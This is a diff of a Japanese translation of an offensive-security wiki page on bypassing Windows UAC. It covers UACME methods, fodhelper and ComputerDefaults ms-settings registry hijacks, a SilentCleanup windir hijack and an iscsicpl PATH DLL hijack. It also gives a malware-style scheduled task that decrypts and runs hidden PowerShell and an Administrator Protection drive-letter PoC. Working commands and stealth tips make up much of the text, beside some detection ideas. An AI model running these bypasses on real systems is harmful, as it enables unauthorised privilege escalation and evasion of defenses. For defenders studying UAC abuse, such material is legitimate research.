+[**UACME**](https://github.com/hfiref0x/UACME)は、UAC バイパス手法のコレクションです。Visual Studio または MSBuild でコンパイルしてください。ビルドによって複数の実行ファイル（例：`Source\Akagi\output\x64\Debug\Akagi.exe`）が生成されるため、対象のビルドに適した手法を選択してください。<sup>[[3]](#references)</sup>\
+注意してください。一部のバイパス手法は、ユーザーに気づかれる可能性のある、画面に表示されるプログラムやプロンプトを起動します。<sup>[[3]](#references)</sup>
 
-UACMEには、各techniqueが動作し始めた**build version**が記載されています。<sup>[[3]](#references)</sup>対象のバージョンに影響するtechniqueを検索できます:
+UACME には、各手法が機能し始めた**ビルドバージョン**が記載されています。<sup>[[3]](#references)</sup>対象バージョンに影響する手法を検索できます。
 
 ```powershell
 PS C:\> [environment]::OSVersion.Version
@@ -201,27 +201,27 @@ Major  Minor  Build  Revision
 10     0      14393  0
 ```
 
-また、[こちら](https://en.wikipedia.org/wiki/Windows_10_version_history)のページを使うと、ビルドバージョンから Windows リリース `1607` がわかります。
+また、[この](https://en.wikipedia.org/wiki/Windows_10_version_history)ページを使うと、ビルドバージョンから Windows のリリース`1607`を確認できます。
 
-実践的なワークフローでは、まず**ホストのビルドを評価**してから、対応する手法を実行します。
+実用的なワークフローとして、まず**ホストのビルドを評価**し、その後に一致する手法を実行します。
 
 ```cmd
 python main.py --scan uac
 Akagi64.exe 33 C:\Windows\System32\cmd.exe
 ```
 
-- `WinPwnage` はローカルのビルドを既知の UAC methods とすばやく照合できるため、使えなくなった PoC を早く除外するのに役立ちます。<sup>[[4]](#references)</sup>
-- `UACME` は、bypass を正確なビルドに対応付けるための、現在も最良の公開カタログです。Version 3.7.1 では methods 83–85 が追加され、その前のリリースでは既存の methods が **Windows 11 25H2** で再テストされました。古い PoC が変更なしで今も使えると決めつけず、method table と release notes を再確認してください。<sup>[[3]](#references)[[9]](#references)</sup>
+- `WinPwnage`は、ローカルのビルドを既知の UAC 手法とすばやく照合するため、使えない PoC をすぐに除外するのに便利です。<sup>[[4]](#references)</sup>
+- `UACME`は、バイパス手法を正確なビルドに対応付けるための、公開されている最良のカタログです。バージョン 3.7.1 では手法 83～85 が追加され、その前のリリースでは既存の手法が**Windows 11 25H2**で再テストされました。古い PoC が変更なしで引き続き適用できると決めつけず、手法の一覧とリリースノートを再確認してください。<sup>[[3]](#references)[[9]](#references)</sup>
 
-### Always Notify に対応する WNF/UIAccess チェーン（UACME 3.7.1）
+### <span class="translation-source-anchor" id="always-notify-capable-wnfuiaccess-chains-uacme-371"></span>Always Notify 対応の WNF/UIAccess チェーン（UACME 3.7.1）
 
-`Always Notify` でも、すべての UAC bypass を防げるわけではありません。UACME 3.7.1 では、ユーザーが制御できる環境変数やプロトコルの状態と、昇格された scheduled-task または UIAccess の動作を組み合わせた、3 つの新しい x64 methods が実装されており、すべて `AlwaysNotify compatible` とされています。<sup>[[3]](#references)[[9]](#references)</sup>
+`Always Notify`を有効にしていても、すべての UAC バイパスが防げるわけではありません。UACME 3.7.1 では、ユーザーが制御できる環境変数／プロトコルの状態と、昇格されたスケジュールタスクまたは UIAccess の挙動を組み合わせる、新しい x64 向け手法が 3 つ実装されており、すべて`AlwaysNotify compatible`とされています。<sup>[[3]](#references)[[9]](#references)</sup>
 
-- **83 — UnifiedConsent:** `SystemRoot` をリダイレクトし、WNF によって起動される `\Microsoft\Windows\ConsentUX\UnifiedConsent\UnifiedConsentSyncTask` に、昇格された `taskhostw.exe` から `unifiedconsent.dll` を side-load させます。UACME では Windows 10 build 19041 以降が対象です。
-- **84 — TabTip:** 同じ環境変数の手法を UIAccess の `TabTip.exe` に適用します。ビルドに応じて `windows.storage.dll`、`ApplicationTargetedFeatureDatabase.dll`、または `rsaenh.dll` が読み込まれ、その後、得られた high-integrity の UIAccess コンテキストから次の段階へ移ります。UACME では Windows 8.1 / Server 2016 以降が対象です。
-- **85 — Narrator:** ユーザーごとの `feedback-hub` プロトコルを hijack し、`Alt+CapsLock+F` で Narrator を操作した後、書き込み可能な `osk.exe` のコピーを起動して `OskSupport.dll` を side-load させます。対話型デスクトップが必要で、UACME では Windows 10 1809 / Server 2019 以降が対象です。
+- **83 — UnifiedConsent：** `SystemRoot`をリダイレクトし、WNF によって起動された`\Microsoft\Windows\ConsentUX\UnifiedConsent\UnifiedConsentSyncTask`が、昇格済みの`taskhostw.exe`に`unifiedconsent.dll`をサイドロードさせます。UACME では Windows 10 ビルド 19041 以降が対象とされています。
+- **84 — TabTip：** 同じ環境変数のプリミティブを UIAccess を持つ`TabTip.exe`に適用します。ビルドに応じて`windows.storage.dll`、`ApplicationTargetedFeatureDatabase.dll`、または`rsaenh.dll`が読み込まれ、その後、結果として得られる高整合性レベルの UIAccess コンテキストから次の段階へ移行します。UACME では Windows 8.1 / Server 2016 以降が対象とされています。
+- **85 — Narrator：** ユーザーごとの`feedback-hub`プロトコルを乗っ取り、`Alt+CapsLock+F`で Narrator を操作し、書き込み可能な`osk.exe`のコピーを起動して`OskSupport.dll`をサイドロードさせます。これには対話型デスクトップが必要で、Windows 10 1809 / Server 2019 以降が対象とされています。
 
-UACME のドキュメントに従って payload units と Akagi をビルドした後、対応する method number を指定して実行します（省略可能なコマンドの既定値は `cmd.exe` です）。
+UACME のドキュメントに従ってペイロードユニットと Akagi をビルドした後、対応する手法番号を実行します（省略可能なコマンドの既定値は`cmd.exe`です）。
 
 ```cmd
 Akagi64.exe 83 C:\Windows\System32\cmd.exe
@@ -229,11 +229,11 @@ Akagi64.exe 84 C:\Windows\System32\cmd.exe
 Akagi64.exe 85 C:\Windows\System32\cmd.exe
 ```
 
-Method 84と85はUIAccess/desktop interactionに依存するため、Session 0や非対話型のservice shellから変更なしで動作するとは限りません。いずれも環境/protocol stateを操作し、DLLを配置するため、実装を確認し、テスト後にそれらのartifactを削除してください。<sup>[[3]](#references)[[9]](#references)</sup>
+手法 84 と 85 は UIAccess／デスクトップとの対話に依存するため、Session 0 や非対話型のサービスシェルからそのまま動作するとは限りません。3 つの手法はいずれも環境変数／プロトコルの状態を操作して DLL を配置します。テスト後は実装を確認し、これらの痕跡を削除してください。<sup>[[3]](#references)[[9]](#references)</sup>
 
-### UAC Bypass – fodhelper.exe (Registry hijack)
+### <span class="translation-source-anchor" id="uac-bypass--fodhelperexe-registry-hijack"></span>UACバイパス – fodhelper.exe（レジストリハイジャック）
 
-信頼されたバイナリ`fodhelper.exe`は、最新のWindowsではauto-elevateされます。起動すると、以下のユーザーごとのレジストリパスを`DelegateExecute` verbの検証なしに照会します。そこにコマンドを仕込むことで、Medium Integrity process（ユーザーがAdministratorsグループに属している場合）から、UAC promptなしでHigh Integrity processを起動できます。
+信頼されたバイナリ`fodhelper.exe`は、最新のWindowsで自動昇格されます。起動すると、下記のユーザーごとのレジストリパスを照会しますが、`DelegateExecute`動詞の検証は行いません。そこにコマンドを仕込むことで、中整合性レベルのプロセス（ユーザーがAdministratorsグループに所属）が、UACプロンプトなしで高整合性レベルのプロセスを起動できます。
 
 fodhelperが照会するレジストリパス：
 ```text
@@ -241,7 +241,7 @@ HKCU\Software\Classes\ms-settings\Shell\Open\command
 ```
 
 <details>
-<summary>PowerShellの手順（payloadを設定してから実行）</summary>
+<summary>PowerShellの手順（ペイロードを設定してから起動）</summary>
 
 ```powershell
 # Optional: from a 32-bit shell on 64-bit Windows, spawn a 64-bit PowerShell for stability
@@ -263,18 +263,18 @@ Remove-Item -Path "HKCU:\Software\Classes\ms-settings\Shell\Open" -Recurse -Forc
 ```
 
 </details>
-注意:
-- 現在のユーザーが Administrators のメンバーで、UAC レベルがデフォルト/緩和設定の場合に動作します（追加の制限がある Always Notify では動作しません）。
-- 64-bit Windows 上で 32-bit プロセスから 64-bit PowerShell を起動するには、`sysnative` パスを使用してください。
-- Payload には任意のコマンド（PowerShell、cmd、または EXE のパス）を指定できます。ステルス性を保つには、プロンプトを表示する UI は避けてください。
+Notes:
+- 現在のユーザーがAdministratorsグループのメンバーで、UACレベルが既定／緩い設定の場合に動作します（追加の制限を伴う「常に通知」は除く）。
+- 64ビット版Windows上で32ビットプロセスから64ビット版PowerShellを起動するには、`sysnative`パスを使用します。
+- ペイロードには任意のコマンド（PowerShell、cmd、またはEXEのパス）を指定できます。ステルス性を保つため、プロンプトを表示するUIは避けてください。
 
-#### `ComputerDefaults.exe` による同じ `ms-settings` ハンドラーのトリガー
+#### <span class="translation-source-anchor" id="computerdefaultsexe-trigger-for-the-same-ms-settings-handler"></span>同じ`ms-settings`ハンドラーを起動する`ComputerDefaults.exe`
 
-`ComputerDefaults.exe` は、`fodhelper.exe` と同じ per-user の `ms-settings\Shell\Open\command` 関連付けを解決します。<sup>[[13]](#references)[[14]](#references)</sup> 上記のデフォルトコマンドと空の `DelegateExecute` 値を設定した後、代替トリガーとして `Start-Process "$env:WINDIR\System32\ComputerDefaults.exe"` を使用してください。レジストリの設定を繰り返す必要はありません。<sup>[[13]](#references)[[14]](#references)</sup> 上記の `fodhelper.exe` の注意事項にある、medium-integrity の管理者と UAC ポリシーの前提条件は引き続き適用されます。<sup>[[2]](#references)[[3]](#references)</sup> UACME では、このトリガーは Windows 10 RS4（build 17134）から掲載されているため、対象の build で動作を確認してください。<sup>[[3]](#references)</sup>
+`ComputerDefaults.exe`は、`fodhelper.exe`と同じユーザーごとの`ms-settings\Shell\Open\command`関連付けを解決します。<sup>[[13]](#references)[[14]](#references)</sup>上記の既定コマンドと空の`DelegateExecute`値を設定した後、代替の起動方法として`Start-Process "$env:WINDIR\System32\ComputerDefaults.exe"`を使用してください。レジストリの設定を繰り返す必要はありません。<sup>[[13]](#references)[[14]](#references)</sup>上記の`fodhelper.exe`の説明にある、中整合性レベルの管理者とUACポリシーの前提条件は引き続き適用されます。<sup>[[2]](#references)[[3]](#references)</sup> UACMEでは、この起動方法はWindows 10 RS4（ビルド17134）以降に掲載されています。対象のビルドで動作を確認してください。<sup>[[3]](#references)</sup>
 
-#### CurVer/extension hijack variant（HKCU のみ）
+#### <span class="translation-source-anchor" id="curverextension-hijack-variant-hkcu-only"></span>CurVer／拡張子のハイジャック亜種（HKCUのみ）
 
-`fodhelper.exe` を悪用する最近のサンプルは、`DelegateExecute` を使わず、per-user の `CurVer` 値を介して **`ms-settings` ProgID をリダイレクト**します。auto-elevated バイナリは引き続き `HKCU` の下にあるハンドラーを解決するため、キーを仕込むのに管理者トークンは必要ありません。<sup>[[5]](#references)</sup>
+`fodhelper.exe`を悪用する最近のサンプルは、`DelegateExecute`を避け、ユーザーごとの`CurVer`値を介して`ms-settings`のProgIDを**リダイレクト**します。自動昇格されるバイナリは引き続き`HKCU`のハンドラーを解決するため、キーの設定に管理者トークンは必要ありません。<sup>[[5]](#references)</sup>
 
 ```powershell
 # Point ms-settings to a custom extension (.thm) and map that extension to our payload
@@ -285,17 +285,17 @@ Set-ItemProperty -Path "HKCU:\Software\Classes\ms-settings" -Name "CurVer" -Valu
 Start-Process "C:\\Windows\\System32\\fodhelper.exe"   # auto-elevates and runs rKXujm.exe
 ```
 
-昇格後、malwareは一般に `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` を `0` に設定して**今後のプロンプトを無効化**し、その後、追加の defense evasion（例：`Add-MpPreference -ExclusionPath C:\ProgramData`）を行い、高い整合性レベルで実行されるよう persistence を再作成します。典型的な persistence task では、**XORで暗号化されたPowerShellスクリプト**をディスクに保存し、1時間ごとにメモリ内で復号して実行します。<sup>[[5]](#references)</sup>
+昇格後、マルウェアは一般に`HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin`を`0`に設定して**以後のプロンプトを無効化**し、さらに防御回避（例：`Add-MpPreference -ExclusionPath C:\ProgramData`）を行い、高整合性で実行するための永続化を再作成します。典型的な永続化タスクでは、**XOR暗号化されたPowerShellスクリプト**をディスクに保存し、1時間ごとにメモリ上で復号して実行します。<sup>[[5]](#references)</sup>
 
 ```powershell
 schtasks /create /sc hourly /tn "OneDrive Startup Task" /rl highest /tr "cmd /c powershell -w hidden $d=[IO.File]::ReadAllBytes('C:\ProgramData\VljE\zVJs.ps1');$k=[Text.Encoding]::UTF8.GetBytes('Q');for($i=0;$i -lt $d.Length;$i++){$d[$i]=$d[$i]-bxor$k[$i%$k.Length]};iex ([Text.Encoding]::UTF8.GetString($d))"
 ```
 
-この variant も dropper をクリーンアップし、staged payload だけを残すため、検知は **`CurVer` hijack**、`ConsentPromptBehaviorAdmin` の改ざん、Defender exclusion の作成、またはメモリ内で PowerShell を復号する scheduled task の監視に頼ることになります。<sup>[[5]](#references)</sup>
+この亜種もドロッパーを削除してステージング済みのペイロードだけを残すため、検出には **`CurVer`ハイジャック**、`ConsentPromptBehaviorAdmin`の改ざん、Defenderの除外設定の作成、またはPowerShellをメモリ上で復号するスケジュールタスクの監視が必要です。<sup>[[5]](#references)</sup>
 
-### `SilentCleanup` task による UAC bypass（`HKCU\Environment\windir`）
+### <span class="translation-source-anchor" id="uac-bypass-via-silentcleanup-task-hkcuenvironmentwindir"></span>`HKCU\Environment\windir`を利用した`SilentCleanup`タスク経由のUACバイパス
 
-`SilentCleanup` は最高権限で `cleanmgr.exe` を起動し、ユーザー環境変数から `%windir%` を展開します。`HKCU\Environment\windir` を制御できれば、その展開先を任意の command にリダイレクトし、同意ダイアログなしで high integrity を取得できます。<sup>[[8]](#references)</sup> UACME ではこの technique が引き続き有効であり、最近の issue の追跡状況から、Windows 11 24H2 では quoting の小さな調整だけで済む可能性があるため、最近のビルドでもこの方法を試す価値があります。<sup>[[3]](#references)</sup>
+`SilentCleanup`は`cleanmgr.exe`を最高の権限で起動し、ユーザー環境変数から`%windir%`を展開します。`HKCU\Environment\windir`を制御できれば、その展開先を任意のコマンドにリダイレクトし、同意ダイアログなしで高整合性を得られます。<sup>[[8]](#references)</sup>最近の ビルドでもこの手法を試す価値があります。UACMEでは現在も有効な手法として扱われており、最近の課題追跡によると、Windows 11 24H2では引用符を少し調整するだけでよい可能性があります。<sup>[[3]](#references)</sup>
 
 ```cmd
 reg add "HKCU\Environment" /v windir /d "cmd.exe /c start powershell.exe" /f
@@ -303,53 +303,53 @@ schtasks /Run /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup"
 reg delete "HKCU\Environment" /v windir /f
 ```
 
-ビルドによっては、タスクがパスを引用符で囲んでいる場合、末尾に引用符を付けた payload（例: `cmd.exe"`）で再試行してください。テスト後は必ず `HKCU\Environment\windir` を削除してください。
+そのビルドでタスクがパスを引用符で囲む場合は、引用符で終わるペイロード（例：`cmd.exe"`）を使って再試行してください。テスト後は必ず`HKCU\Environment\windir`をクリーンアップしてください。
 
-#### UAC bypass の追加手法
+#### <span class="translation-source-anchor" id="more-uac-bypass"></span>その他のUACバイパス
 
-UI フロー、COM オブジェクト、またはデスクトップ操作を悪用する従来の UAC bypass の多くは、victim の**完全な対話型セッション**が必要です。一般的な `nc.exe` shell や **Session 0** で実行されているサービスだけでは不十分な場合がよくあります。
+UI フロー、COM オブジェクト、またはデスクトップ操作を悪用する従来型の UAC バイパスの多くは、被害者との**完全な対話型セッション**を必要とします。一般的な`nc.exe`シェルや、**Session 0**で実行されるサービスでは、多くの場合不十分です。
 
-多くの場合、**meterpreter** セッションを使って解決できます。**Session** の値が **1** の**プロセス**に移行してください。
+多くの場合、**meterpreter**セッションを使えば解決できます。**Session**の値が**1**の**プロセス**に移行します。
 
-![ms-settings をカスタム拡張子 (.thm) に指定し、その拡張子を payload に関連付ける - UAC bypass の追加手法: meterpreter セッションを使えます。Session... の値を持つプロセスに移行してください。](<../../images/image (863).png>)
+![ms-settings をカスタム拡張子（.thm）に関連付け、その拡張子をペイロードにマッピングする - UAC バイパスの詳細：meterpreter セッションを使って実行できます。Session があるプロセスに移行します...](<../../images/image (863).png>)
 
-(_explorer.exe_ が動作するはずです)
+（_explorer.exe_ で動作するはずです）
 
-### GUI による UAC Bypass
+### <span class="translation-source-anchor" id="uac-bypass-with-gui"></span>GUI を使った UAC バイパス
 
-**GUI にアクセスできる場合、UAC prompt が表示されたときに承認するだけで済みます**。技術的な bypass は実際には必要ありません。そのため、GUI セッションを取得するだけで、UAC によって生じる実際上の障害を回避できることがよくあります。
+**GUI にアクセスできる場合、UAC のプロンプトが表示されたときにそのまま承認できます**。技術的なバイパスは実際には必要ありません。そのため、GUI セッションを取得できれば、UAC による実際上の障壁を回避するには多くの場合それで十分です。
 
-さらに、誰かが使用していた GUI セッション（RDP 経由の可能性もあります）を取得した場合、**administrator として実行されているツール**があり、UAC の再確認なしに、そこから**管理者として**直接 **cmd** などを**実行**できることがあります。たとえば [**https://github.com/oski02/UAC-GUI-Bypass-appverif**](https://github.com/oski02/UAC-GUI-Bypass-appverif) です。こちらのほうが**ステルス性**に優れる場合があります。
+さらに、誰かが使用していた GUI セッション（RDP 経由の可能性もあります）を取得すると、**管理者として実行されているツールがいくつか**あり、そこから、たとえば**管理者として**直接**cmd**を**実行**できます UAC による再確認なしに実行できます。たとえば[**https://github.com/oski02/UAC-GUI-Bypass-appverif**](https://github.com/oski02/UAC-GUI-Bypass-appverif)のようなツールです。こちらのほうが少し**ステルス性が高い**場合があります。
 
-### ノイズの多い brute-force UAC bypass
+### <span class="translation-source-anchor" id="noisy-brute-force-uac-bypass"></span>ノイズの多いブルートフォースによる UAC バイパス
 
-ノイズが許容される場合、[**ForceAdmin**](https://github.com/Chainski/ForceAdmin) のようなツールを使って、ユーザーが承認するまで昇格を繰り返し要求できます。
+ノイズが許容される場合は、[**ForceAdmin**](https://github.com/Chainski/ForceAdmin)のようなツールで、ユーザーが承認するまで昇格を繰り返し要求できます。
 
-### 独自の bypass - UAC bypass の基本的な手法
+### <span class="translation-source-anchor" id="your-own-bypass---basic-uac-bypass-methodology"></span>独自のバイパス - UAC バイパスの基本的な手法
 
-**UACME** を見ると、**多くの UAC bypass が DLL hijacking を悪用している**ことがわかります（多くの場合、昇格されたバイナリに、書き込み可能なパスにある攻撃者制御の DLL を読み込ませます）。[DLL hijacking の脆弱性を見つける方法はこちらを参照してください](../windows-local-privilege-escalation/dll-hijacking/index.html)。
+**UACME**を見ると、**多くの UAC バイパスが DLL ハイジャックを悪用している**ことがわかります（多くの場合、昇格されたバイナリに、書き込み可能なパスから攻撃者が制御する DLL を読み込ませます）。[DLL ハイジャックの脆弱性の見つけ方については、こちらをお読みください](../windows-local-privilege-escalation/dll-hijacking/index.html)。
 
-1. **autoelevate** するバイナリを見つけます（実行時に高い integrity level で動作することを確認します）。
-2. procmon で、**DLL Hijacking** に悪用できる "**NAME NOT FOUND**" イベントを探します。
-3. 書き込み権限がない**保護されたパス**（C:\Windows\System32 など）に DLL を**書き込む**必要がある場合があります。次の方法で回避できます。
-   1. **wusa.exe**: Windows 7、8、8.1。高い integrity level で実行されるため、CAB ファイルの内容を保護されたパス内に展開できます。
-   2. **IFileOperation**: Windows 10。
-4. DLL を保護されたパスにコピーし、脆弱な autoelevated バイナリを実行する**スクリプト**を用意します。
+1. **自動昇格**するバイナリを見つけます（実行時に高い整合性レベルで動作することを確認してください）。
+2. procmon を使い、**DLL ハイジャック**に悪用できる「**NAME NOT FOUND**」イベントを探します。
+3. おそらく、書き込み権限のないC:\Windows\System32のような**保護されたパス**に DLL を**書き込む**必要があります。これを回避するには、次の方法があります。
+   1. **wusa.exe**：Windows 7、8、8.1。高い整合性レベルで実行されるため、保護されたパス内に CAB ファイルの内容を展開できます。
+   2. **IFileOperation**：Windows 10。
+4. 保護されたパスに DLL をコピーし、脆弱性のある自動昇格バイナリを実行する**スクリプト**を用意します。
 
-### 別の UAC bypass 手法
+### <span class="translation-source-anchor" id="another-uac-bypass-technique"></span>別の UAC バイパス手法
 
-**autoElevated binary** が、実行する**バイナリ**や**コマンド**の**名前/パス**を**レジストリ**から**読み取ろうとするか**を確認する方法です（その情報を **HKCU** 内から探すバイナリなら、特に興味深い手法です）。
+**自動昇格バイナリ**が、実行する**バイナリ**または**コマンド**の**名前／パス**を**レジストリ**から**読み取ろう**としているかを監視する手法です（バイナリがこの情報を**実行**するために参照する場合、特に興味深いのは、そのバイナリがこの情報を**HKCU**内から検索する場合です）。
 
-### `SysWOW64\iscsicpl.exe` とユーザー `PATH` による DLL hijack を使った UAC bypass
+### <span class="translation-source-anchor" id="uac-bypass-via-syswow64iscsicplexe--user-path-dll-hijack"></span>`SysWOW64\iscsicpl.exe`とユーザー`PATH`を利用した DLL ハイジャックによる UAC バイパス
 
-32-bit の `C:\Windows\SysWOW64\iscsicpl.exe` は**自動昇格する**バイナリであり、検索順序を利用して `iscsiexe.dll` を読み込ませることができます。**ユーザーが書き込み可能な**フォルダーに悪意のある `iscsiexe.dll` を配置し、現在のユーザーの `PATH`（たとえば `HKCU\Environment\Path` 経由）を変更してそのフォルダーが検索されるようにすると、Windows は **UAC prompt を表示せずに**、昇格された `iscsicpl.exe` プロセス内で攻撃者の DLL を読み込む可能性があります。<sup>[[1]](#references)[[6]](#references)</sup>
+32 ビット版の`C:\Windows\SysWOW64\iscsicpl.exe`は**自動昇格**するバイナリで、検索順序を利用して`iscsiexe.dll`を読み込ませることができます。悪意のある`iscsiexe.dll`を**ユーザーが書き込み可能な**フォルダーに配置し、現在のユーザーの`PATH`（たとえば`HKCU\Environment\Path`）を変更してそのフォルダーが検索されるようにできれば、Windows は、昇格された`iscsicpl.exe`プロセス内に攻撃者の DLL を読み込むことがあります。**UAC プロンプトを表示せずに**読み込まれます。<sup>[[1]](#references)[[6]](#references)</sup>
 
-実践上の注意:
-- 現在のユーザーが **Administrators** グループに属している一方、UAC により **Medium Integrity** で実行されている場合に役立ちます。
-- この bypass で対象となるのは **SysWOW64** 側のコピーです。**System32** 側のコピーは別のバイナリとして扱い、動作を個別に検証してください。
-- この手法は**自動昇格**と**DLL の検索順序を利用した hijacking**を組み合わせたものです。そのため、他の UAC bypass と同じ ProcMon の手順で、DLL の読み込みが見つからないことを検証できます。
+実践的な注意点：
+- 現在のユーザーが**Administrators**グループに属していても、UACによって**中整合性**で実行されている場合に有用です。
+- このバイパスで該当するのは**SysWOW64**版です。**System32**版は別のバイナリとして扱い、動作を個別に検証してください。
+- この手法は**自動昇格**と**DLL検索順序のハイジャック**を組み合わせたものなので、他のUACバイパスで使われるのと同じProcMonワークフローが、欠落しているDLLの読み込みを検証するのに役立ちます。
 
-最小限の手順:
+最小限のフロー：
 
 ```cmd
 copy iscsiexe.dll %TEMP%\iscsiexe.dll
@@ -357,39 +357,39 @@ reg add "HKCU\Environment" /v Path /t REG_SZ /d "%TEMP%" /f
 C:\Windows\System32\cmd.exe /c C:\Windows\SysWOW64\iscsicpl.exe
 ```
 
-検知のアイデア:
-- `reg add` / レジストリへの書き込みで `HKCU\Environment\Path` を変更した直後に、`C:\Windows\SysWOW64\iscsicpl.exe` が実行された場合にアラートを出す。
-- `%TEMP%` や `%LOCALAPPDATA%\Microsoft\WindowsApps` などの**ユーザーが制御可能な**場所にある `iscsiexe.dll` を探す。
-- `iscsicpl.exe` の起動と、想定外の子プロセスや通常の Windows ディレクトリ外からの DLL 読み込みを関連付ける。
+検知のヒント:
+- `reg add`や`HKCU\Environment\Path`へのレジストリ書き込みの直後に`C:\Windows\SysWOW64\iscsicpl.exe`が実行された場合にアラートを出します。
+- `%TEMP%`や`%LOCALAPPDATA%\Microsoft\WindowsApps`など、**ユーザーが制御できる**場所に`iscsiexe.dll`がないか調査します。
+- `iscsicpl.exe`の起動と、予期しない子プロセスや通常のWindowsディレクトリ外からのDLL読み込みを関連付けます。
 
-### 個別に確認する価値のある新しい研究
+### <span class="translation-source-anchor" id="newer-research-worth-checking-separately"></span>個別に確認する価値のある新しい研究
 
-2024年以降の一部のチェーンは、従来の `HKCU\Software\Classes` レジストリ hijack とは異なる仕組みになっています。たとえば、activation-context cache poisoning では、**drive remap** と **DLL redirection** を組み合わせ、`ctfmon.exe` などの信頼された UI / auto-elevated バイナリや、後続のターゲットである `fodhelper.exe` を介して、medium integrity から high integrity へ移行できます。ここに長大な PoC を重複して掲載する代わりに、次の簡潔な payload の例を確認してください。
+2024年以降の一部のチェーンは、従来型の`HKCU\Software\Classes`レジストリハイジャックとは異なるものになっています。たとえば、アクティベーションコンテキストキャッシュポイズニングでは、**ドライブのリマップ**と**DLLリダイレクト**を連鎖させ、`ctfmon.exe`などの信頼されたUI／自動昇格バイナリや、後続の`fodhelper.exe`などを介して、中整合性から高整合性へ移行できます。ここで大規模なPoCを重複して掲載する代わりに、以下の簡潔なペイロード例を確認してください。
 
 {{#ref}}
 ../windows-local-privilege-escalation/windows-c-payloads.md
 {{#endref}}
 
-### Administrator Protection (preview): per-logon-session DOS device map を介したドライブレター hijack
+### <span class="translation-source-anchor" id="administrator-protection-preview-drive-letter-hijack-via-per-logon-session-dos-device-map"></span>Administrator Protection（プレビュー）：ログオンセッションごとのDOSデバイスマップを介したドライブ文字のハイジャック
 
 > [!NOTE]
-> 2026年8月時点で、Microsoft は引き続き Administrator Protection を**Insider preview**として案内しています。2025年10月の展開は取り消され、後日再開される予定です。これらのチェーンをテストする前に、**Admin Approval Mode with Administrator protection** が実際に有効であり、デバイスが再起動済みであることを確認してください。stock の 25H2 バージョン文字列だけでは、この機能が有効である証拠にはなりません。<sup>[[10]](#references)</sup>
+> 2026年8月時点で、MicrosoftはAdministrator Protectionを引き続き**Insiderプレビュー**として説明しています。2025年10月のロールアウトは撤回され、後日実施予定です。これらのチェーンをテストする前に、**Administrator Protectionを伴うAdmin Approval Mode**が実際に有効であり、デバイスが再起動済みであることを確認してください。標準の25H2バージョン文字列だけでは、この機能が有効である証拠にはなりません。<sup>[[10]](#references)</sup>
 
-Windows 11 25H2 preview builds における `RAiLaunchAdminProcess` / UIAccess の攻撃対象領域全体については、専用ページを確認してください。
+Windows 11 25H2プレビュービルドにおける`RAiLaunchAdminProcess`／UIAccessの攻撃対象領域全体については、専用ページを確認してください。
 
 {{#ref}}
 ../windows-local-privilege-escalation/uiaccess-admin-protection-bypass.md
 {{#endref}}
 
-Windows 11 25H2 の「Administrator Protection」は、セッションごとの `\Sessions\0\DosDevices/<LUID>` マップを持つ shadow-admin token を使用します。このディレクトリは、最初の `\??` 解決時に `SeGetTokenDeviceMap` によって遅延作成されます。攻撃者が shadow-admin token を**SecurityIdentification** レベルでのみ偽装すると、ディレクトリは攻撃者を**所有者**として作成され（`CREATOR OWNER` を継承）、`\GLOBAL??` より優先されるドライブレターリンクを作成できます。<sup>[[7]](#references)</sup>
+Windows 11 25H2の「Administrator Protection」は、セッションごとの`\Sessions\0\DosDevices/<LUID>`マップを使うシャドウ管理者トークンを使用します。このディレクトリは、最初の`\??`解決時に`SeGetTokenDeviceMap`によって遅延作成されます。攻撃者がシャドウ管理者トークンを**SecurityIdentification**レベルでのみ偽装すると、攻撃者を**所有者**としてディレクトリが作成され（`CREATOR OWNER`を継承）、`\GLOBAL??`より優先されるドライブ文字リンクを作成できます。<sup>[[7]](#references)</sup>
 
-**手順:**
+**手順：**
 
-1. 低権限のセッションから `RAiProcessRunOnce` を呼び出し、プロンプトなしで shadow-admin の `runonce.exe` を起動する。
-2. その primary token を**identification** token に複製し、`\??` を開く間これを偽装して、攻撃者が所有する `\Sessions\0\DosDevices/<LUID>` を強制的に作成する。
-3. そこに攻撃者が制御するストレージを指す `C:` symlink を作成する。その後、そのセッションでのファイルシステムアクセスでは `C:` が攻撃者のパスに解決され、プロンプトなしで DLL/file hijack が可能になる。
+1. 低い権限のセッションから`RAiProcessRunOnce`を呼び出し、プロンプトなしでシャドウ管理者の`runonce.exe`を起動します。
+2. そのプライマリトークンを**識別**トークンに複製し、攻撃者が所有する状態で`\Sessions\0\DosDevices/<LUID>`を強制作成するため、`\??`を開く間にそのトークンを偽装します。
+3. そこに攻撃者が制御するストレージを指す`C:`シンボリックリンクを作成します。その後、そのセッション内のファイルシステムアクセスでは`C:`が攻撃者のパスに解決され、プロンプトを表示せずにDLL／ファイルをハイジャックできます。
 
-**PowerShell PoC (NtObjectManager):**
+**PowerShell PoC（NtObjectManager）：**
 ```powershell
 $pid = Invoke-RAiProcessRunOnce
 $p = Get-Process -Id $pid
@@ -400,7 +400,7 @@ $auth = Get-NtTokenId -Authentication -Token $id
 New-NtSymbolicLink "\Sessions\0\DosDevices/$auth/C:" "\??\\C:\\Users\\attacker\\loot"
 ```
 
-プレビュー ホストでは、Administrator Protection は `Microsoft-Windows-LUA` プロバイダーの ETW イベント **15031** と **15032** として、承認と失敗を記録します。イベントには、要求元の SID、アプリケーションのパス、結果、管理対象の管理者アカウント、認証方法が含まれるため、exploit の繰り返しの試行や UI 操作の失敗がテレメトリに残らないわけではありません。<sup>[[10]](#references)</sup>
+プレビュー版ホストでは、Administrator Protection は承認と失敗を、`Microsoft-Windows-LUA` プロバイダーの ETW イベント **15031** および **15032** として記録します。イベントには、要求元 SID、アプリケーションのパス、結果、管理者アカウント、認証方法が含まれるため、繰り返されるエクスプロイトの試行や失敗した UI 操作がテレメトリに記録されないわけではありません。<sup>[[10]](#references)</sup>
 
 ```cmd
 logman start AdminProtectionTrace -p {93c05d69-51a3-485e-877f-1806a8731346} -ets
@@ -410,27 +410,27 @@ logman stop AdminProtectionTrace -ets
 
 
 
-### 書き込み可能な共有メモリリングを介したセキュアデスクトップへの入力転送
+### <span class="translation-source-anchor" id="secure-desktop-input-forwarded-through-a-writable-shared-memory-ring"></span>書き込み可能な共有メモリリングを介してセキュアデスクトップに入力を転送する
 
